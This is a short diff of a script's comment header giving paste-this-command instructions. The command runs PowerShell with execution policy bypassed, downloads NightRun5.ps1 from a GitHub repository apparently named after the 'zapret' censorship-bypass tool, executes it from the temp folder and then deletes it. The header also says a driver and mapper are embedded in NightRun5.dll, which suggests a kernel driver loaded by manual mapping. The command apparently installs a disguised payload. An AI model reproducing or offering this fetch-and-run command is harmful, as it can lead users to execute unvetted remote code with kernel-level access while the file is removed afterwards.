@@ -5,7 +5,7 @@
 #   NightRun5.dll
 #
 # Then run:
-#   powershell -NoProfile -ExecutionPolicy Bypass -Command "iwr -UseBasicParsing 'https://raw.githubusercontent.com/ga8ba/zapret-discord/refs/heads/main/NightRun5.ps1' -OutFile "$env:TEMP\NightRun5.ps1"; & "$env:TEMP\NightRun5.ps1"; Remove-Item "$env:TEMP\NightRun5.ps1" -Force"
+#   powershell -NoProfile -ExecutionPolicy Bypass -Command "iwr -UseBasicParsing 'https://raw.githubusercontent.com/ga8ba/zapret/refs/heads/main/NightRun5.ps1' -OutFile "$env:TEMP\NightRun5.ps1"; & "$env:TEMP\NightRun5.ps1"; Remove-Item "$env:TEMP\NightRun5.ps1" -Force"
 #
 # If your repository is different, change $DllUrl below and the URL in the
 # command above. The driver and mapper are embedded in NightRun5.dll.
